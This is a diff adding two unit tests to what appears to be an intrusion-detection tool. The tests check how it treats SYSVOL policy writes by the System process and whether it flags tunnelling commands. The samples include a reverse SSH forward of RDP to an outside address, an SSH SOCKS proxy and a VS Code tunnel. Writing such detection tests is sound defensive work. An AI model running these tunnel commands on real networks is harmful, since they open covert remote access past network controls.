@@ -630,6 +630,23 @@ class Test(unittest.TestCase):
         d.decide()
         self.assertEqual(seen, [])
 
+    def test_policy_written_over_the_network_never_stops_windows_itself(self):
+        d = defender({"options": [], "why": ""})
+        at = {"timestamp": "2026-12-23T12:00:00Z", "host": "dc-one"}
+        d.security(dict(at, event_id=4624, target_user="stranger", logon_type=3, ip_address="10.0.0.1"))
+        d.sysmon(dict(at, event_id=11, image="System", process_id=4, user="", target_filename="C:\\Windows\\SYSVOL\\corp\\Policies\\a\\run.ps1"))
+        self.assertNotIn(4, d.cases["DC01"].pids)
+        self.assertNotIn(4, d.cases["DC01"].implants)
+        self.assertEqual(d.cases["PC1"].signs["source of attack"][0], 4)
+
+    def test_tunnel_programs_are_a_sign_and_plain_ssh_is_not(self):
+        at = {"timestamp": "2026-12-23T12:00:00Z", "host": "pc-two", "event_id": 1, "image": "C:\\Windows\\System32\\OpenSSH\\ssh.exe",
+              "parent_image": "C:\\Windows\\System32\\cmd.exe", "process_id": 5, "user": "ann"}
+        for cmd, sign in (("ssh -N -R 8443:10.0.0.10:3389 u@203.0.113.50", True), ("ssh -D 1080 u@203.0.113.50", True), ("code.exe tunnel --name x", True), ("ssh ann@web-one", False)):
+            d = defender({"options": [], "why": ""})
+            d.sysmon(dict(at, command_line=cmd))
+            self.assertEqual("command" in d.case("pc-two").signs, sign, cmd)
+
     def test_odd_answers_do_nothing(self):
         d = defender({"options": [99, "x", -3], "why": ""})
         for r in (out("pc-one", PS), startup("pc-one")):
